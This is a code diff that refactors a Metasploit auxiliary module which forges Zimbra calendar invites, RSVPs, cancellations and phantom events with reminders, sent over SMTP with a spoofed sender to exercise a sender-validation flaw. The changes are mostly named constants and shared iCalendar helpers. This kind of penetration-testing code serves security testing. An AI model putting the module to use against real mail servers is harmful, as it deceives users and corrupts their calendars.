@@ -3,15 +3,24 @@
 # Current source: https://github.com/rapid7/metasploit-framework
 ##
 
+require 'msf/core/exploit/remote/http/zimbra/calendar'
+
 class MetasploitModule < Msf::Auxiliary
   include Msf::Exploit::Remote::HTTP::Zimbra
   include Msf::Exploit::Remote::SMTPDeliver
+  include Msf::Exploit::Remote::HTTP::Zimbra::Calendar
   include Msf::Exploit::Retry
   include Msf::Auxiliary::Report
   prepend Msf::Exploit::Remote::AutoCheck
 
   ZIMBRA_ACCOUNT_NS = Msf::Exploit::Remote::HTTP::Zimbra::ACCOUNT_NAMESPACE
   ZIMBRA_MAIL_NS = 'urn:zimbraMail'
+
+  # Input-policy bounds; these are not claims about SMTP's protocol limits.
+  MAX_ADDRESS_BYTES = 320
+  MAX_TEXT_BYTES = 512
+  MAX_SEQUENCE = 2_147_483_647
+  MAX_REMINDER_MINUTES = 525_600
 
   # Zimbra uses a reserved folder ID for Trash, independent of the localized folder name.
   # https://github.com/Zimbra/zm-mailbox/blob/develop/common/src/java/com/zimbra/common/mailbox/FolderConstants.java
@@ -102,6 +111,7 @@ class MetasploitModule < Msf::Auxiliary
         OptInt.new('VERIFY_TIMEOUT', [true, 'Seconds to wait for the verified Calendar result', 30])
       ]
     )
+    # SMTPDeliver registers a single OptAddress RHOST for the chosen relay.
     deregister_options('RHOSTS')
   end
 
@@ -167,32 +177,32 @@ class MetasploitModule < Msf::Auxiliary
 
   def option_error
     %w[MAILFROM MAILTO ORGANIZER SUBJECT].each do |option|
-      reason = single_line_error(datastore[option], option, option == 'SUBJECT' ? 512 : 320)
+      reason = single_line_error(datastore[option], option, option == 'SUBJECT' ? MAX_TEXT_BYTES : MAX_ADDRESS_BYTES)
       return reason if reason
     end
     %w[LOCATION DESCRIPTION].each do |option|
-      reason = single_line_error(datastore[option], option, 512, allow_empty: true)
+      reason = single_line_error(datastore[option], option, MAX_TEXT_BYTES, allow_empty: true)
       return reason if reason
     end
 
     if %w[RSVP_FORGE CANCEL_MODIFY].include?(action.name)
-      reason = single_line_error(datastore['UID'], 'UID', 512)
+      reason = single_line_error(datastore['UID'], 'UID', MAX_TEXT_BYTES)
       return reason if reason
     elsif datastore['UID'].present?
-      reason = single_line_error(datastore['UID'], 'UID', 512)
+      reason = single_line_error(datastore['UID'], 'UID', MAX_TEXT_BYTES)
       return reason if reason
     end
 
     if action.name == 'RSVP_FORGE'
-      reason = single_line_error(datastore['ATTENDEE'], 'ATTENDEE', 320)
+      reason = single_line_error(datastore['ATTENDEE'], 'ATTENDEE', MAX_ADDRESS_BYTES)
       return reason if reason
       return 'MAILFROM must differ from ATTENDEE to exercise the sender-validation failure' if same_address?('MAILFROM', 'ATTENDEE')
     elsif same_address?('MAILFROM', 'ORGANIZER')
       return 'MAILFROM must differ from ORGANIZER to exercise the sender-validation failure'
     end
 
-    return 'SEQUENCE must be between 0 and 2,147,483,647' unless datastore['SEQUENCE'].between?(0, 2_147_483_647)
-    return 'REMINDER_MINUTES must be between 0 and 525,600' unless datastore['REMINDER_MINUTES'].between?(0, 525_600)
+    return "SEQUENCE must be between 0 and #{MAX_SEQUENCE}" unless datastore['SEQUENCE'].between?(0, MAX_SEQUENCE)
+    return "REMINDER_MINUTES must be between 0 and #{MAX_REMINDER_MINUTES}" unless datastore['REMINDER_MINUTES'].between?(0, MAX_REMINDER_MINUTES)
     return 'VERIFY_TIMEOUT must be between 1 and 120' unless datastore['VERIFY_TIMEOUT'].between?(1, 120)
 
     start_time = datastore['START_TIME']
@@ -328,24 +338,24 @@ class MetasploitModule < Msf::Auxiliary
     fields = [
       'BEGIN:VCALENDAR',
       'VERSION:2.0',
-      "PRODID:-//#{ical_text(Faker::App.name)}//#{Faker::App.version}//EN",
+      "PRODID:-//#{zimbra_ical_text(Faker::App.name)}//#{Faker::App.version}//EN",
       "METHOD:#{context[:method]}",
       'BEGIN:VEVENT',
       "ORGANIZER:mailto:#{context[:organizer]}",
       attendee_field(context),
-      "UID:#{ical_text(context[:uid])}",
+      "UID:#{zimbra_ical_text(context[:uid])}",
       "DTSTAMP:#{Time.now.utc.strftime('%Y%m%dT%H%M%SZ')}",
       "SEQUENCE:#{context[:sequence]}",
-      "SUMMARY:#{ical_text(context[:subject])}",
+      "SUMMARY:#{zimbra_ical_text(context[:subject])}",
       "DTSTART:#{context[:start_time]}",
       "DTEND:#{context[:end_time]}"
     ]
-    fields << "LOCATION:#{ical_text(context[:location])}" if context[:location].present? || modifies_existing?(context)
-    fields << "DESCRIPTION:#{ical_text(context[:description])}" if context[:description].present? || modifies_existing?(context)
+    fields << "LOCATION:#{zimbra_ical_text(context[:location])}" if context[:location].present? || modifies_existing?(context)
+    fields << "DESCRIPTION:#{zimbra_ical_text(context[:description])}" if context[:description].present? || modifies_existing?(context)
     fields << (context[:method] == 'CANCEL' ? 'STATUS:CANCELLED' : 'STATUS:CONFIRMED')
     fields.concat(alarm_fields(context))
     fields.concat(['END:VEVENT', 'END:VCALENDAR', ''])
-    fields.map { |field| fold_ical(field) }.join("\r\n")
+    fields.map { |field| zimbra_ical_fold(field) }.join("\r\n")
   end
 
   def attendee_field(context)
@@ -364,20 +374,6 @@ class MetasploitModule < Msf::Auxiliary
     return [] unless context[:action] == 'PHANTOM_INJECT' && context[:reminder].positive?
 
     ['BEGIN:VALARM', "TRIGGER:-PT#{context[:reminder]}M", 'ACTION:DISPLAY', 'DESCRIPTION:Meeting reminder', 'END:VALARM']
-  end
-
-  def ical_text(value)
-    value.gsub(/[\\;,]/) { |character| "\\#{character}" }
-  end
-
-  def fold_ical(line)
-    # RFC 5545 section 3.1 recommends a 75-octet limit, including continuation whitespace.
-    chunks = [String.new]
-    line.each_char do |character|
-      chunks << ' '.dup if chunks.last.bytesize + character.bytesize > 75
-      chunks.last << character
-    end
-    chunks.join("\r\n")
   end
 
   def deliver!(context)
